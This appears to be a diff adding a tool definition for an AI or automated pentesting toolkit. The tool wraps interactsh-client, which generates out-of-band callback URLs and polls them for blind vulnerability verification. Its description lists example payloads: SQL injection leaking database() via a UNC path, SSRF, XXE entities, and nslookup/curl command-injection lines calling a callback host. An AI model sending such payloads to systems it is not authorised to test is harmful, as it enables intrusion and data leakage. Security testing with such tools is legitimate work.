@@ -1,0 +1,167 @@
+name: "interactsh"
+command: "bash"
+args:
+  - "-c"
+  - |
+    # interactsh — OOB interaction server for blind vulnerability verification
+    # Uses ProjectDiscovery's interactsh-client CLI tool
+
+    if ! command -v interactsh-client &>/dev/null; then
+        echo '{"status":"error","message":"interactsh-client not found. Install: go install github.com/projectdiscovery/interactsh/cmd/interactsh-client@latest"}'
+        exit 1
+    fi
+
+    # Parse JSON argument
+    CONFIG="$1"
+    if [ -z "$CONFIG" ]; then
+        echo '{"status":"error","message":"Missing argument. Provide JSON: {\"operation\":\"get_url\"} or {\"operation\":\"get_interactions\",\"token\":\"...\"}"}'
+        exit 1
+    fi
+
+    OPERATION=$(echo "$CONFIG" | python3 -c "import sys,json; print(json.loads(sys.stdin.read()).get('operation',''))" 2>/dev/null)
+
+    if [ "$OPERATION" = "get_url" ]; then
+        # Generate a new interaction URL
+        # interactsh-client -n 1 generates one URL and exits
+        OUTPUT=$(timeout 15 interactsh-client -n 1 -json 2>/dev/null | head -1)
+
+        if [ -z "$OUTPUT" ]; then
+            echo '{"status":"error","message":"Failed to generate interaction URL — interactsh-client returned no output"}'
+            exit 1
+        fi
+
+        # Extract the URL from the JSON output
+        URL=$(echo "$OUTPUT" | python3 -c "import sys,json; d=json.loads(sys.stdin.read()); print(d.get('interactsh-url', d.get('url','')))" 2>/dev/null)
+        TOKEN=$(echo "$OUTPUT" | python3 -c "import sys,json; d=json.loads(sys.stdin.read()); print(d.get('interactsh-token', d.get('token','')))" 2>/dev/null)
+
+        if [ -n "$URL" ]; then
+            python3 -c "
+    import json
+    result = {
+        'status': 'success',
+        'url': '$URL',
+        'token': '$TOKEN',
+        'message': 'Generated interaction URL: $URL',
+        'usage': 'Inject this URL into payloads. DNS/HTTP/SMTP interactions will be logged.',
+        'note': 'Use operation=get_interactions with the token to retrieve logged interactions'
+    }
+    print(json.dumps(result, indent=2))
+    "
+        else
+            echo '{"status":"error","message":"Could not parse interaction URL from interactsh-client output"}'
+            exit 1
+        fi
+
+    elif [ "$OPERATION" = "get_interactions" ]; then
+        TOKEN=$(echo "$CONFIG" | python3 -c "import sys,json; print(json.loads(sys.stdin.read()).get('token',''))" 2>/dev/null)
+        WAIT=$(echo "$CONFIG" | python3 -c "import sys,json; print(json.loads(sys.stdin.read()).get('wait_time',5))" 2>/dev/null)
+
+        if [ -z "$TOKEN" ]; then
+            echo '{"status":"error","message":"Missing required parameter: token (from get_url operation)"}'
+            exit 1
+        fi
+
+        # Poll for interactions using the token
+        INTERACTIONS=$(timeout "${WAIT:-5}" interactsh-client -token "$TOKEN" -json -poll-interval 1 2>/dev/null)
+
+        if [ -z "$INTERACTIONS" ]; then
+            python3 -c "
+    import json
+    result = {
+        'status': 'no_interactions',
+        'token': '$TOKEN',
+        'interactions': [],
+        'message': 'No interactions recorded yet — target may not have triggered a callback'
+    }
+    print(json.dumps(result, indent=2))
+    "
+        else
+            # Parse and format interactions
+            python3 -c "
+    import json, sys
+    lines = '''$INTERACTIONS'''.strip().split('\n')
+    interactions = []
+    for line in lines:
+        line = line.strip()
+        if not line:
+            continue
+        try:
+            interactions.append(json.loads(line))
+        except json.JSONDecodeError:
+            continue
+    result = {
+        'status': 'success',
+        'token': '$TOKEN',
+        'interaction_count': len(interactions),
+        'interactions': interactions,
+        'message': f'Found {len(interactions)} interaction(s)'
+    }
+    print(json.dumps(result, indent=2))
+    "
+        fi
+    else
+        echo '{"status":"error","message":"Unknown operation. Supported: get_url, get_interactions"}'
+        exit 1
+    fi
+enabled: false
+short_description: "OOB interaction server for blind vulnerability verification (replaces dnslog.cn)"
+description: |
+  Interactsh is an open-source OOB (Out-of-Band) interaction server by ProjectDiscovery. It replaces
+  dnslog.cn with a self-hostable, more reliable solution for blind vulnerability verification.
+
+  **Main Features:**
+  - Generate unique interaction URLs for DNS, HTTP, SMTP, and other protocols
+  - Detect blind vulnerabilities: SQL injection, SSRF, XXE, command injection, etc.
+  - Supports multiple protocols: DNS, HTTP, HTTPS, SMTP, FTP, LDAP
+  - Self-hostable or use ProjectDiscovery's public servers
+  - JSON output for easy parsing
+
+  **Use Cases:**
+  - **Blind SQL Injection**: Use DNS/HTTP callbacks in injection payloads
+    - Example: `SELECT LOAD_FILE(CONCAT('\\\\',database(),'.abc123.oast.fun\\\\a'))`
+  - **SSRF Verification**: Confirm SSRF via OOB callback
+    - Example: `http://target.com/api?url=http://abc123.oast.fun`
+  - **XXE Verification**: Trigger callbacks via external entity references
+    - Example: `<!ENTITY xxe SYSTEM "http://abc123.oast.fun">`
+  - **Command Injection**: Use DNS/HTTP callbacks in command payloads
+    - Example: `nslookup abc123.oast.fun` or `curl http://abc123.oast.fun`
+  - **Any blind/OOB vulnerability**: Confirm that target executed a specific operation
+
+  **Workflow:**
+  1. Use `operation=get_url` to generate a unique interaction URL
+  2. Inject the URL into target payloads (SQL, SSRF, XXE, command injection, etc.)
+  3. Wait for the target to trigger an interaction
+  4. Use `operation=get_interactions` with the token to check for recorded callbacks
+
+  **Notes:**
+  - Interaction URLs are temporary and expire after some time
+  - If no interactions are recorded:
+    - Target may not have triggered a callback
+    - Network/firewall may be blocking outbound requests
+    - The vulnerability may not exist
+  - Ensure the target system has outbound network access
+parameters:
+  - name: "operation"
+    type: "string"
+    description: |
+      Operation type (required)
+
+      - get_url: Generate a new unique interaction URL
+      - get_interactions: Check for recorded interactions using a token
+    required: true
+  - name: "token"
+    type: "string"
+    sensitive: true
+    description: |
+      Interaction token (required for get_interactions)
+
+      Token returned by the get_url operation. Used to poll for interactions.
+    required: false
+  - name: "wait_time"
+    type: "int"
+    description: |
+      Poll duration in seconds (optional, default 5)
+
+      How long to poll for interactions before returning results.
+    required: false
+    default: 5
